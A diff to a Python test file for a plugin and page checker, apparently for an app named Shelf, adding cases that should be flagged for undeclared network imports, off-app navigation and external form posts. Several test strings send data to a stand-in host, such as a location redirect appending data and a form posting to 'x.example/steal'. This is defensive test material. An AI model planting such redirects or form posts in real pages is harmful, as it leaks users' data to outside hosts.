@@ -148,6 +148,21 @@ def test_check_network_without_permission_fails(tmp_path):
     assert not any('"network"' in f for f in ok.failures)
 
 
+def test_check_more_network_modules(tmp_path):
+    codes = ["import smtplib\n", "from ftplib import FTP\n", "import imaplib\n", "import poplib\n", "import xmlrpc.client\n",
+             "from xmlrpc import client\n", "import urllib3\n", "import httpx\n", "import aiohttp\n", "import websocket\n",
+             "from websockets.sync.client import connect\n", "import socketserver\n", "import telnetlib\n",
+             "import asyncio\nasync def f():\n    await asyncio.open_connection('x', 1)\n",
+             "from asyncio import start_server\n",
+             "import asyncio\nasync def f():\n    await asyncio.get_running_loop().create_connection(None, 'x', 1)\n"]
+    for i, code in enumerate(codes):
+        r = check.check(declared(tmp_path, HEAD + code, [], id=f"more-{i}"), run_tests=False)
+        assert any('"network"' in f for f in r.failures), (code, r.markdown())
+    # asyncio on its own is no network
+    r = check.check(declared(tmp_path, HEAD + "import asyncio\nasync def f():\n    await asyncio.sleep(0)\n", [], id="more-ok"), run_tests=False)
+    assert not any('"network"' in f for f in r.failures), r.markdown()
+
+
 def test_check_legacy_network_passes(tmp_path):
     r = check.check(plugin(tmp_path, HEAD + "import urllib.request\ndef f(ctx):\n    ctx.http.get('x')\n"), run_tests=False)
     assert r.ok, r.markdown()
@@ -187,7 +202,9 @@ def paged(tmp_path, files, id="paged"):
 def test_page_navigation_fails(tmp_path):
     bad = ['location = "https://x.example/?d=" + data', "window.location.href='https://x.example'",
            'location.assign("https://x.example")', "document.location.replace(u)", 'window.open("https://x.example")',
-           "top.location.href = u", "parent.location = u", "location.search = '?leak=1'"]
+           "top.location.href = u", "parent.location = u", "location.search = '?leak=1'",
+           "document.location = u", "globalThis.location.href = u", "self.location += '?x'", 'window["location"] = u',
+           "window['location'].href = u", "location.href=u", "x = 1; location = u"]
     for i, line in enumerate(bad):
         r = check.check(paged(tmp_path, {"app.js": f"const a = 1;\n{line};\n"}, id=f"nav-{i}"), run_tests=False)
         assert any("`pages/app.js:2`" in f and "shelf.open" in f for f in r.failures), (line, r.markdown())
@@ -197,14 +214,20 @@ def test_page_navigation_fails(tmp_path):
     assert not r.ok, r.markdown()
     fine = ("if (location.hash === '#a' || location == x) {}\nconst here = location.href;\nshelf.open({ page: 'b.html' });\n"
             "shelf.openLink('https://example.com');\nlocation.hash = '#top';\n")
-    r = check.check(paged(tmp_path, {"app.js": fine, "style.css": "a { top: 0 } /* location = x */"}, id="nav-ok"), run_tests=False)
+    fine += ("song.location = 'x';\nlet location = 1;\nconst  location = 2;\nthis.$location = 3;\n"
+             "window.location.hash = '#b';\nif (window.location == y) {}\n")
+    html = '<div data-location="x"></div>\n<p data-location=1>'
+    r = check.check(paged(tmp_path, {"app.js": fine, "index.html": html, "style.css": "a { top: 0 } /* location = x */"},
+                          id="nav-ok"), run_tests=False)
     assert r.ok and any("pages stay in Shelf" in p for p in r.passed), r.markdown()
 
 
 def test_page_external_form_fails(tmp_path):
     for i, html in enumerate(['<a href="https://x.example" target="_blank">x</a>', "<A TARGET=_top\n HREF='//x.example/a'>x</A>",
                               '<form method="post" action="https://x.example/steal">', "<form action=//x.example>",
-                              '<button formaction="http://x.example">go</button>']):
+                              '<button formaction="http://x.example">go</button>',
+                              '<area shape="rect" href="https://x.example" target="_blank">',
+                              '<a title="a > b" href="https://x.example" target="_blank">x</a>']):
         r = check.check(paged(tmp_path, {"index.html": "<p>hi</p>\n" + html}, id=f"out-{i}"), run_tests=False)
         assert any("`pages/index.html:2`" in f and "shelf.openLink" in f for f in r.failures), (html, r.markdown())
     fine = ('<a href="https://example.com">site</a>\n<a href="other.html" target="_self">next</a>\n'
